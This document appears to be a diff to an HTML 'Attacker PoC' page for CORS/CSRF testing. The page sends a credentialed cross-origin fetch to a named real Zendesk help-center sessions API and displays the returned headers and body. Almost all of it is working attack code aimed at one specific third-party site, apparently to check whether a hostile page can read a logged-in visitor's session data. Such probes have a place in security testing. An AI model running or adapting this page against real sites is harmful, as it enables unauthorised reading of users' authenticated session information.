@@ -1,22 +1,39 @@
 <!doctype html>
 <html>
-<head><meta charset="utf-8"><title>Attacker PoC</title></head>
+<head>
+  <meta charset="utf-8">
+  <title>Attacker PoC — CORS/CSRF test</title>
+  <style>body{font-family:system-ui;max-width:900px;padding:18px}</style>
+</head>
 <body>
-<h3>Attacker test page</h3>
-<button id="run">Run fetch to target</button>
-<pre id="out"></pre>
+  <h2>Attacker PoC — CORS/CSRF</h2>
+  <p>Target: <code>https://redoxengine.zendesk.com/api/v2/help_center/sessions.json</code></p>
+  <button id="tryFetch">Run fetch (credentials: include)</button>
+  <pre id="out" style="white-space:pre-wrap;border:1px solid #ccc;padding:10px;margin-top:10px"></pre>
+
 <script>
-document.getElementById('run').onclick = async () => {
+document.getElementById('tryFetch').onclick = async () => {
   const out = document.getElementById('out');
+  out.textContent = 'Running fetch... (this page origin: ' + location.origin + ')';
   try {
     const r = await fetch('https://redoxengine.zendesk.com/api/v2/help_center/sessions.json', {
       method: 'GET',
-      credentials: 'include' // important to include cookies
+      credentials: 'include' // try to send cookies
     });
     const text = await r.text();
-    out.textContent = `Status: ${r.status}\nHeaders:\n${[...r.headers].map(h=>h.join(': ')).join('\n')}\n\nBody:\n${text}`;
+    out.textContent = [
+      'Fetch finished.',
+      'Status: ' + r.status,
+      'OK?: ' + r.ok,
+      'Response headers:',
+      ...Array.from(r.headers.entries()).map(h => h.join(': ')),
+      '',
+      'Body:',
+      text
+    ].join('\n');
   } catch (e) {
-    out.textContent = 'Fetch blocked or error: ' + e;
+    out.textContent = 'Fetch failed / blocked by CORS. Error: ' + e;
+    console.error(e);
   }
 };
 </script>
